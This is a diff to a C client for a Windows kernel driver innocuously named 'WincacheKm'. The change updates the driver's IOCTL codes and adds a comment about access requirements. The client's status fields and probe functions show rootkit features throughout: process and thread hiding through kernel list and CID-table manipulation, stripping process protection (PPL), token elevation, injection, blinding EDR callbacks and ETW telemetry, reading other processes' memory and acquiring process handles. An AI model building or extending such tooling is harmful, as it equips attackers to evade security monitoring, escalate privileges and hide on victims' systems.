@@ -159,12 +159,17 @@ static BOOL nt_proc_exists(const char* image)
 typedef struct _KM_STATUS { ULONG enabled, deny, linksOff, hiddenCount, policyLoaded, filterOn, regCallbackOn, objCbOn, cntEnumKey, cntEnumVal, cntQueryVal, lastErr, imgCount, pathCount, regKeyCount, regValCount, reloads; WCHAR img0[32]; WCHAR path0[80]; ULONG obStatus; ULONG hiddenPid; ULONG hiddenPid2; ULONG tWanted; ULONG tFound; ULONG cntBypass; ULONG inReg; ULONG tN; ULONG tW[12]; ULONG tF[12]; ULONG obCalls; ULONG obMatched; ULONG obStage; ULONG obLastPid; ULONG cidFound; ULONG cidThHid; ULONG commHooked; ULONG commCalls; ULONG commDbg; ULONG wfpOn, wfpErr, wfpFilters, wfpAppCount, devOn, blkProc, blkImg, pplCount, pplOff, tokCount, tokOff; ULONG injOk, injErr, injLdr, injKern, elevDone, elevOld, elevNew, privDone, privErr; ULONG blindOn, blindMask, blindErr, selfProt, selfDenies; ULONG etwOn, etwErr, etwEn; ULONGLONG etwVar, etwEntry, etwGuid, etwHandle; } KM_STATUS;
 #pragma pack(pop)
 
+/* IOCTL codes: CTL_CODE(FILE_DEVICE_UNKNOWN, 0x801..0x809, METHOD_BUFFERED,
+   FILE_WRITE_DATA) = 0x22A004 .. 0x22A024.  The kernel dispatch requires
+   FILE_WRITE_DATA (open the device with GENERIC_READ|GENERIC_WRITE, as below) and
+   an elevated Administrators / LocalSystem token. */
+
 static void ioctl_status(void)
 {
     HANDLE d = CreateFileA("\\\\.\\WincacheKm", GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
     if (d == INVALID_HANDLE_VALUE) { printf("IOCTL_OPEN_FAIL=%lu\n", GetLastError()); return; }
     KM_STATUS s; DWORD got = 0;
-    if (DeviceIoControl(d, 0x222004, NULL, 0, &s, sizeof(s), &got, NULL)) {
+    if (DeviceIoControl(d, 0x22A004, NULL, 0, &s, sizeof(s), &got, NULL)) {
         printf("KM_STATUS enabled=%lu deny=%lu linksOff=0x%lX hidden=%lu polLoaded=%lu filter=%lu regcb=%lu objcb=%lu dev=%lu blkP=%lu blkI=%lu ppl=%lu pplOff=0x%lX tok=%lu tokOff=0x%lX inj=%lu injErr=0x%lX ldr=%lu kern=%lu ele=%lu eleOld=0x%lX eleNew=0x%lX priv=%lu privErr=0x%lX blind=%lu bmask=0x%lX berr=%lu selfp=%lu sdeny=%lu etw=%lu etwErr=%lu etwEn=%lu etwVar=0x%llX etwEntry=0x%llX etwGuid=0x%llX etwHandle=0x%llX\n",
             s.enabled, s.deny, s.linksOff, s.hiddenCount, s.policyLoaded, s.filterOn, s.regCallbackOn, s.objCbOn, s.devOn, s.blkProc, s.blkImg, s.pplCount, s.pplOff, s.tokCount, s.tokOff, s.injOk, s.injErr, s.injLdr, s.injKern, s.elevDone, s.elevOld, s.elevNew, s.privDone, s.privErr, s.blindOn, s.blindMask, s.blindErr, s.selfProt, s.selfDenies, s.etwOn, s.etwErr, s.etwEn, s.etwVar, s.etwEntry, s.etwGuid, s.etwHandle);
         char i0[64], p0[160];
@@ -195,7 +200,7 @@ static void set_off(unsigned long off)
     HANDLE d = CreateFileA("\\\\.\\WincacheKm", GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
     if (d == INVALID_HANDLE_VALUE) { printf("OPEN_FAIL=%lu\n", GetLastError()); return; }
     ULONG v = (ULONG)off; DWORD got = 0;
-    if (DeviceIoControl(d, 0x222010, &v, sizeof(v), NULL, 0, &got, NULL)) printf("SETOFF=0x%lX ok\n", v);
+    if (DeviceIoControl(d, 0x22A010, &v, sizeof(v), NULL, 0, &got, NULL)) printf("SETOFF=0x%lX ok\n", v);
     else printf("SETOFF_FAIL=%lu\n", GetLastError());
     CloseHandle(d);
 }
@@ -205,7 +210,7 @@ static void dump_walk(void)
     HANDLE d = CreateFileA("\\\\.\\WincacheKm", GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
     if (d == INVALID_HANDLE_VALUE) { printf("DUMP_OPEN_FAIL=%lu\n", GetLastError()); return; }
     KM_DUMP k; DWORD got = 0;
-    if (DeviceIoControl(d, 0x22200C, NULL, 0, &k, sizeof(k), &got, NULL)) {
+    if (DeviceIoControl(d, 0x22A00C, NULL, 0, &k, sizeof(k), &got, NULL)) {
         printf("DUMP linksOff=0x%lX count=%lu cands=%lu\n", k.linksOff, k.count, k.candCount);
         for (ULONG i = 0; i < k.candCount && i < 48; i++) printf("  CAND[%lu] off=0x%lX count=%lu\n", i, k.candOff[i], k.candCounts[i]);
         printf("  V1D8 good=%lu bad=%lu reason=%lu badPid=%lu\n", k.vGood, k.vBad, k.vReason, k.vBadPid);
@@ -222,7 +227,7 @@ static void cid_info(void)
     HANDLE d = CreateFileA("\\\\.\\WincacheKm", GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
     if (d == INVALID_HANDLE_VALUE) { printf("CID_OPEN_FAIL=%lu\n", GetLastError()); return; }
     KM_CID_INFO c; DWORD got = 0;
-    if (DeviceIoControl(d, 0x222014, NULL, 0, &c, sizeof(c), &got, NULL)) {
+    if (DeviceIoControl(d, 0x22A014, NULL, 0, &c, sizeof(c), &got, NULL)) {
         printf("CID found=%lu level=%lu okSys=%lu myPid=%lu myEntryOk=%lu thHid=%lu saveN=%lu err=%lu\n",
             c.found, c.level, c.okSys, c.myPid, c.myEntryOk, c.thHid, c.saveN, c.err);
         printf("CID_ADDR table=0x%llX myLo=0x%llX myDecoded=0x%llX myExpected=0x%llX\n",
@@ -249,7 +254,7 @@ static void ppl_info(DWORD pid)
     if (d == INVALID_HANDLE_VALUE) { printf("PPL_OPEN_FAIL=%lu\n", GetLastError()); return; }
     KM_PPL_INFO i; DWORD got = 0;
     i.pid = pid; i.ok = 0; i.prot = i.sig = i.sec = i.rsv = 0;
-    if (DeviceIoControl(d, 0x222018, &i, sizeof(i), &i, sizeof(i), &got, NULL))
+    if (DeviceIoControl(d, 0x22A018, &i, sizeof(i), &i, sizeof(i), &got, NULL))
         printf("PPL pid=%lu ok=%lu prot=0x%02X sig=%u sec=%u\n", pid, i.ok, i.prot, i.sig, i.sec);
     else printf("PPL_IOCTL_FAIL=%lu\n", GetLastError());
     CloseHandle(d);
@@ -262,7 +267,7 @@ static void aux_info(void)
     HANDLE d = CreateFileA("\\\\.\\WincacheKm", GENERIC_READ | GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
     if (d == INVALID_HANDLE_VALUE) { printf("AUX_OPEN_FAIL=%lu\n", GetLastError()); return; }
     KM_AUX_INFO a; DWORD got = 0; memset(&a, 0, sizeof(a));
-    if (DeviceIoControl(d, 0x22201C, NULL, 0, &a, sizeof(a), &got, NULL)) {
+    if (DeviceIoControl(d, 0x22A01C, NULL, 0, &a, sizeof(a), &got, NULL)) {
         a.foundName[63] = 0;
         printf("AUX count=%lu found=%lu status=0x%lX name=%s\n", a.count, a.found, (unsigned long)a.status,
                a.found ? (char*)a.foundName : "-");
@@ -280,7 +285,7 @@ static BOOL drv_read(DWORD pid, ULONG64 addr, ULONG size, KM_READ_IO* o)
     if (d == INVALID_HANDLE_VALUE) return FALSE;
     KM_READ_REQ r; r.pid = pid; r.size = size; r.addr = addr;
     DWORD got = 0;
-    BOOL ok = DeviceIoControl(d, 0x222020, &r, sizeof(r), o, sizeof(*o), &got, NULL);
+    BOOL ok = DeviceIoControl(d, 0x22A020, &r, sizeof(r), o, sizeof(*o), &got, NULL);
     CloseHandle(d);
     return ok;
 }
@@ -342,7 +347,7 @@ static void hget_probe(DWORD pid, ULONG access)
     if (d == INVALID_HANDLE_VALUE) { printf("HGET_OPEN_FAIL=%lu\n", GetLastError()); return; }
     KM_HANDLE_REQ r; r.pid = pid; r.access = access;
     KM_HANDLE_IO o; memset(&o, 0, sizeof(o)); DWORD got = 0;
-    BOOL ok = DeviceIoControl(d, 0x222024, &r, sizeof(r), &o, sizeof(o), &got, NULL);
+    BOOL ok = DeviceIoControl(d, 0x22A024, &r, sizeof(r), &o, sizeof(o), &got, NULL);
     CloseHandle(d);
     if (!ok) { printf("HGET_IOCTL_FAIL=%lu\n", GetLastError()); return; }
     printf("HGET pid=%lu st=0x%lX access=0x%lX handle=0x%llX\n", pid, o.st, o.access, (unsigned long long)o.handle);
